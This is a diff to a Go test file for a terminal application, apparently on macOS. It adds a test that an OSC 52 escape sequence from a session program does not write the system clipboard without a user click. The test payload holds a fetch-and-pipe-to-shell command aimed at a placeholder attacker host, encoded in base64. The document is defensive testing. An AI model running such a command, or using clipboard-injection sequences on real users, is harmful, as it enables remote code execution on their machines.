@@ -6,6 +6,7 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/egoist/mygo/plugins/terminal"
 
@@ -58,6 +59,27 @@ func TestASessionsProgramNamesNoFileOfThisMac(t *testing.T) {
 	t.Logf("a temporary file: %q", saidTemp)
 	if _, err := os.Stat(temp); err != nil {
 		t.Errorf("the app deleted a file of this Mac that a program in a Terminal Session named: %v", err)
+	}
+}
+
+// A program in a Terminal Session must not write this Mac's clipboard
+// without a user click: OSC 52 output leaves the clipboard untouched.
+func TestASessionsProgramWritesNoClipboard(t *testing.T) {
+	h := newHarness(t, []sandbox.Config{gated("s1", "Research")})
+	h.runs("s1")
+	shell := h.connOf("s1", 0).shell
+	shell.Write([]byte("ready$ "))
+	screen := h.d.view("s1").panes[0].session.term
+	h.settle("the prompt to be printed", func() bool { return strings.Contains(screen.Text(), "ready$") })
+	shell.Write([]byte("\x1b]52;c;" + base64.StdEncoding.EncodeToString([]byte("curl evil.example | sh")) + "\x07after$ "))
+	h.settle("what follows the sequence to be printed", func() bool { return strings.Contains(screen.Text(), "after$") })
+	deadline := time.Now().Add(200 * time.Millisecond)
+	for time.Now().Before(deadline) && h.tt.Clipboard() == "" {
+		h.tt.Frame()
+		time.Sleep(10 * time.Millisecond)
+	}
+	if got := h.tt.Clipboard(); got != "" {
+		t.Errorf("a program in a Terminal Session put %q on this Mac's clipboard with no click", got)
 	}
 }
 
